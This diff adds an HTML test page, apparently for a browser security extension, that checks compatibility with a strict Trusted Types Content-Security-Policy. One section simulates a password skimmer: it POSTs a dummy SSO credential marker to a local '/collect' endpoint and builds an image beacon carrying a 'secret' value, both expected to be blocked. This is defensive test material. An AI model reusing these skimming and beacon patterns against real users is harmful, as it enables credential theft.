@@ -1,0 +1,165 @@
+<!doctype html>
+<html lang="zh-Hant">
+<head>
+  <meta charset="UTF-8" />
+  <meta http-equiv="Content-Security-Policy" content="require-trusted-types-for 'script'; trusted-types basalt-enterprise-app" />
+  <title>企業級嚴格 Trusted Types CSP 網站相容性實測（模擬 Google Workspace / GitHub / YouTube 架構）</title>
+  <style>
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+    body {
+      font-family: -apple-system, BlinkMacSystemFont, "Inter", "Noto Sans TC", sans-serif;
+      background: #1C1D20;
+      color: #D8DCE2;
+      max-width: 820px;
+      margin: 36px auto;
+      padding: 0 24px 64px;
+      line-height: 1.6;
+      color-scheme: dark;
+    }
+    h1 { font-size: 19px; margin-bottom: 6px; }
+    .sub { color: #949BA6; font-size: 13px; margin-bottom: 18px; }
+    .card {
+      background: #232529;
+      border: 1px solid #2F3238;
+      border-radius: 10px;
+      padding: 16px 18px;
+      margin-bottom: 14px;
+    }
+    .editor {
+      background: #18191C;
+      border: 1px solid #2F3238;
+      border-radius: 7px;
+      padding: 10px 12px;
+      min-height: 64px;
+      font-size: 13px;
+      color: #D8DCE2;
+      margin: 10px 0;
+    }
+    input[type="password"], input[type="search"] {
+      background: #18191C;
+      border: 1px solid #2F3238;
+      color: #D8DCE2;
+      border-radius: 6px;
+      padding: 7px 11px;
+      font-size: 13px;
+      width: 260px;
+    }
+    button {
+      background: #5B7A92;
+      color: #F2F4F7;
+      border: none;
+      border-radius: 7px;
+      padding: 7px 14px;
+      font-size: 12.5px;
+      font-weight: 500;
+      cursor: pointer;
+      margin-right: 6px;
+    }
+    .res {
+      margin-top: 10px;
+      font-family: ui-monospace, SFMono-Regular, Menlo, monospace;
+      font-size: 12px;
+      color: #92B9A1;
+    }
+  </style>
+</head>
+<body>
+  <h1>企業級嚴格 Trusted Types CSP 架構相容性實測</h1>
+  <p class="sub">此頁面啟用與 Google Docs / Gmail / YouTube / GitHub 相同的 <code>require-trusted-types-for 'script'</code> 政策，任何未經授權的 <code>innerHTML</code> 字串寫入皆會被瀏覽器核心拋出例外。</p>
+
+  <div class="card">
+    <h3>1. TrustedHTML 政策渲染、富文本編輯器（contenteditable）與即時搜尋</h3>
+    <div id="tt-render-box" style="margin-top:8px;font-size:13px;color:#A6C0D6;">等待渲染...</div>
+    <div id="rich-editor" class="editor" contenteditable="true">這是一段模擬雲端文件／網頁信箱的富文本編輯區，測試選取、輸入與 DOM 異動監聽零干擾。</div>
+    <div style="display:flex;gap:8px;align-items:center;flex-wrap:wrap;">
+      <input id="tt-search" type="search" value="quarterly report" />
+      <button id="btn-tt-normal" type="button">執行 TrustedHTML 渲染與同站 API 請求</button>
+    </div>
+    <div id="res-tt-normal" class="res">尚未執行</div>
+  </div>
+
+  <div class="card">
+    <h3>2. 嚴格 Trusted Types 環境下的跨站防側錄與 Shadow Banner 掛載</h3>
+    <p style="font-size:12.5px;color:#949BA6;margin-bottom:10px;">驗證當此嚴格 CSP 頁面觸發高風險攔截並掛載 Basalt Shadow DOM 通知卡片時，絕不觸發任何 TrustedHTML 違規錯誤。</p>
+    <div style="display:flex;gap:8px;align-items:center;flex-wrap:wrap;">
+      <input id="tt-pwd" type="password" name="enterprise_pwd" autocomplete="current-password" value="" placeholder="Enterprise SSO Password" />
+      <button id="btn-tt-skimmer" type="button">測試嚴格 CSP 下攔截跨站偷傳與通知顯示</button>
+    </div>
+    <div id="res-tt-skimmer" class="res">尚未執行</div>
+  </div>
+
+  <script>
+    let cspViolationCount = 0;
+    document.addEventListener('securitypolicyviolation', () => {
+      cspViolationCount++;
+    });
+
+    const policy = window.trustedTypes
+      ? window.trustedTypes.createPolicy('basalt-enterprise-app', {
+          createHTML: (s) => s
+        })
+      : { createHTML: (s) => s };
+
+    document.getElementById('btn-tt-normal').addEventListener('click', async () => {
+      let rawInnerHtmlBlockedByBrowser = false;
+      try {
+        // Verify browser is genuinely enforcing require-trusted-types-for 'script'
+        const probe = document.createElement('div');
+        probe.innerHTML = '<span>raw-untrusted</span>';
+      } catch {
+        rawInnerHtmlBlockedByBrowser = true;
+      }
+
+      let policyRenderOk = false;
+      try {
+        const box = document.getElementById('tt-render-box');
+        box.innerHTML = policy.createHTML('<strong>TrustedHTML Policy Render OK</strong> — workspace ready');
+        policyRenderOk = box.textContent.includes('TrustedHTML Policy Render OK');
+      } catch {
+        policyRenderOk = false;
+      }
+
+      let apiOk = false;
+      try {
+        const r = await fetch('/api/login', { method: 'POST', body: JSON.stringify({ q: document.getElementById('tt-search').value }) });
+        apiOk = r.ok;
+      } catch {
+        apiOk = false;
+      }
+
+      document.getElementById('res-tt-normal').textContent =
+        `瀏覽器強制TrustedTypes=${rawInnerHtmlBlockedByBrowser} | 合法TrustedHTML渲染=${policyRenderOk} | 同站API正常=${apiOk}`;
+    });
+
+    document.getElementById('btn-tt-skimmer').addEventListener('click', async () => {
+      const violationsBefore = cspViolationCount;
+      const pwd = document.getElementById('tt-pwd');
+      pwd.value = 'dummy-sso-credential';
+      pwd.dispatchEvent(new Event('input', { bubbles: true }));
+      const _read = pwd.value;
+
+      let skimmerBlocked = false;
+      try {
+        await fetch('http://localhost:4174/collect', { method: 'POST', body: 'leak=enterprise_sso' });
+      } catch {
+        skimmerBlocked = true;
+      }
+
+      // Also test Range.createContextualFragment blocking under Trusted Types (must NOT throw TrustedHTML error!)
+      let fragSafeUnderTT = false;
+      try {
+        const frag = document.createRange().createContextualFragment('<img src="http://localhost:4174/pixel.gif?d=secret123456789012">');
+        fragSafeUnderTT = frag instanceof DocumentFragment && frag.childNodes.length === 0;
+      } catch {
+        fragSafeUnderTT = false;
+      }
+
+      await new Promise((r) => setTimeout(r, 120));
+      const basaltBannerViolations = cspViolationCount - violationsBefore;
+
+      document.getElementById('res-tt-skimmer').textContent =
+        `跨站竊資攔截=${skimmerBlocked} | Fragment安全阻斷=${fragSafeUnderTT} | 插件CSP違規數=${basaltBannerViolations}`;
+    });
+  </script>
+</body>
+</html>
